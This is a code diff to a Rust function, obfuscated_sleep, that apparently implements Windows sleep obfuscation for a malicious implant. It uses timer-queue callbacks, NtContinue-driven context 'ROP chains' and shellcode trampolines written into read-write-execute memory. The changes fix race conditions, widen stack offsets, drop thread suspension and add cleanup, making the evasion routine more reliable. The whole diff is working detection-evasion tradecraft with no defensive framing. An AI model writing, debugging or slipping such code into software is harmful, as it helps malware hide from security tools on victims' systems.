@@ -5,7 +5,7 @@ use std::time::Duration;
 
 #[cfg(windows)]
 use windows::Win32::{
-    Foundation::{CloseHandle, HANDLE, BOOLEAN},
+    Foundation::{CloseHandle, HANDLE, BOOLEAN, INVALID_HANDLE_VALUE},
     System::{
         Diagnostics::Debug::CONTEXT,
         Diagnostics::ToolHelp::{
@@ -40,37 +40,10 @@ pub fn obfuscated_sleep(duration: Duration) {
         let nt_continue_addr = GetProcAddress(ntdll, windows::core::s!("NtContinue")).unwrap();
         let rtl_exit_user_thread_addr = GetProcAddress(ntdll, windows::core::s!("RtlExitUserThread")).unwrap();
 
-        let mut suspended_threads: Vec<HANDLE> = Vec::new();
-        let current_pid = GetCurrentProcessId();
-        let current_tid = GetCurrentThreadId();
-
-        if let Ok(h_snapshot) = CreateToolhelp32Snapshot(TH32CS_SNAPTHREAD, 0) {
-            let mut te32 = THREADENTRY32::default();
-            te32.dwSize = std::mem::size_of::<THREADENTRY32>() as u32;
-
-            if Thread32First(h_snapshot, &mut te32).is_ok() {
-                loop {
-                    if te32.th32OwnerProcessID == current_pid && te32.th32ThreadID != current_tid
-                        && let Ok(h_thread) = OpenThread(THREAD_SUSPEND_RESUME, false, te32.th32ThreadID) {
-                            SuspendThread(h_thread);
-                            suspended_threads.push(h_thread);
-                        }
-                    if Thread32Next(h_snapshot, &mut te32).is_err() {
-                        break;
-                    }
-                }
-            }
-            let _ = CloseHandle(h_snapshot);
-        }
-
         // Use MANUAL RESET event (true) so ALL threads wake up when signaled
         let h_event = CreateEventW(None, true, false, None).unwrap();
         let h_timer_queue = CreateTimerQueue().unwrap();
 
-
-        
-
-        
         // We need an event to wait on
         // ---------------------------------------------------------
         // Build the ROP Chains in the Context Structures
@@ -86,14 +59,9 @@ pub fn obfuscated_sleep(duration: Duration) {
             restored: bool,
         }
         
-        static mut OBF_VARS: *mut ObfVars = std::ptr::null_mut();
-        
-        if OBF_VARS.is_null() {
-            let layout = std::alloc::Layout::new::<ObfVars>();
-            OBF_VARS = std::alloc::alloc_zeroed(layout) as *mut ObfVars;
-        }
-        
-        let obf_vars = &mut *OBF_VARS;
+        let layout = std::alloc::Layout::new::<ObfVars>();
+        let obf_vars_ptr = std::alloc::alloc_zeroed(layout) as *mut ObfVars;
+        let obf_vars = &mut *obf_vars_ptr;
         
         obf_vars.sleep_time_ms = sleep_time_ms;
         obf_vars.h_event = h_event;
@@ -102,18 +70,14 @@ pub fn obfuscated_sleep(duration: Duration) {
         obf_vars.rtl_exit_user_thread_addr = rtl_exit_user_thread_addr as u64;
         obf_vars.nt_continue_addr = nt_continue_addr as u64;
 
-        static mut SHELLCODE_ADDR: *mut c_void = std::ptr::null_mut();
-        
-        if SHELLCODE_ADDR.is_null() {
-            SHELLCODE_ADDR = windows::Win32::System::Memory::VirtualAlloc(
-                None,
-                0x1000,
-                windows::Win32::System::Memory::MEM_COMMIT | windows::Win32::System::Memory::MEM_RESERVE,
-                windows::Win32::System::Memory::PAGE_EXECUTE_READWRITE,
-            );
-        }
+        let shellcode_addr = windows::Win32::System::Memory::VirtualAlloc(
+            None,
+            0x1000,
+            windows::Win32::System::Memory::MEM_COMMIT | windows::Win32::System::Memory::MEM_RESERVE,
+            windows::Win32::System::Memory::PAGE_EXECUTE_READWRITE,
+        );
 
-        obf_vars.trampoline_base = SHELLCODE_ADDR as u64;
+        obf_vars.trampoline_base = shellcode_addr as u64;
 
         // Build 2 trampolines to perfectly sequence the ROP chain
         let mut shellcode: Vec<u8> = vec![];
@@ -134,7 +98,7 @@ pub fn obfuscated_sleep(duration: Duration) {
             shellcode.extend_from_slice(&[0xFF, 0xE0]);
         }
 
-        std::ptr::copy_nonoverlapping(shellcode.as_ptr(), SHELLCODE_ADDR as *mut u8, shellcode.len());
+        std::ptr::copy_nonoverlapping(shellcode.as_ptr(), shellcode_addr as *mut u8, shellcode.len());
 
         unsafe extern "system" fn timer_callback(param: *mut c_void, _timer_or_wait_fired: BOOLEAN) {
             unsafe {
@@ -164,7 +128,7 @@ pub fn obfuscated_sleep(duration: Duration) {
             let trampoline_base = obf_vars.trampoline_base;
 
             // Context 0: WaitForSingleObject (Sleep)
-            let mut safe_rsp = base_rsp - 0x100;
+            let mut safe_rsp = base_rsp - 0x1000; // Increase stack gap to prevent overlapping with timer thread
             safe_rsp &= !0xF; // 16-byte align
             let caller_rsp = safe_rsp - 0x20; // 32 bytes shadow space
             let final_rsp = caller_rsp - 0x8; // Simulate CALL pushing return address
@@ -178,7 +142,7 @@ pub fn obfuscated_sleep(duration: Duration) {
 
             // Context 1: SetEvent
             obf_vars.contexts[1] = obf_vars.contexts[0];
-            let mut safe_rsp = base_rsp - 0x200;
+            let mut safe_rsp = base_rsp - 0x1200;
             safe_rsp &= !0xF;
             let caller_rsp = safe_rsp - 0x20;
             let final_rsp = caller_rsp - 0x8;
@@ -200,20 +164,26 @@ pub fn obfuscated_sleep(duration: Duration) {
         let flags = windows::Win32::System::Threading::WORKER_THREAD_FLAGS(0); // Standard worker thread
         
         let mut timer_handle = HANDLE(0);
-        windows::Win32::System::Threading::CreateTimerQueueTimer(&mut timer_handle, h_timer_queue, Some(timer_callback), Some(OBF_VARS as *const c_void), 100, 0, flags).unwrap();
+        windows::Win32::System::Threading::CreateTimerQueueTimer(
+            &mut timer_handle, 
+            h_timer_queue, 
+            Some(timer_callback), 
+            Some(obf_vars_ptr as *const c_void), 
+            100, 
+            0, 
+            flags
+        ).unwrap();
         
         WaitForSingleObject(h_event, windows::Win32::System::Threading::INFINITE);
         
-        // Let the worker threads finish terminating before our local variables are freed
-        std::thread::sleep(std::time::Duration::from_millis(100));
-        
+        // Use INVALID_HANDLE_VALUE (-1) to WAIT for the worker thread to finish completely!
+        // This eliminates the race condition where DeleteTimerQueueEx was returning immediately
+        // while the worker thread was still restoring its context.
+        let _ = windows::Win32::System::Threading::DeleteTimerQueueEx(h_timer_queue, INVALID_HANDLE_VALUE);
         let _ = CloseHandle(h_event);
-        let _ = windows::Win32::System::Threading::DeleteTimerQueueEx(h_timer_queue, HANDLE(0));
-
-        for h_thread in suspended_threads {
-            ResumeThread(h_thread);
-            let _ = CloseHandle(h_thread);
-        }
+        
+        windows::Win32::System::Memory::VirtualFree(shellcode_addr, 0, windows::Win32::System::Memory::MEM_RELEASE).unwrap();
+        std::alloc::dealloc(obf_vars_ptr as *mut u8, layout);
     }
 }
 
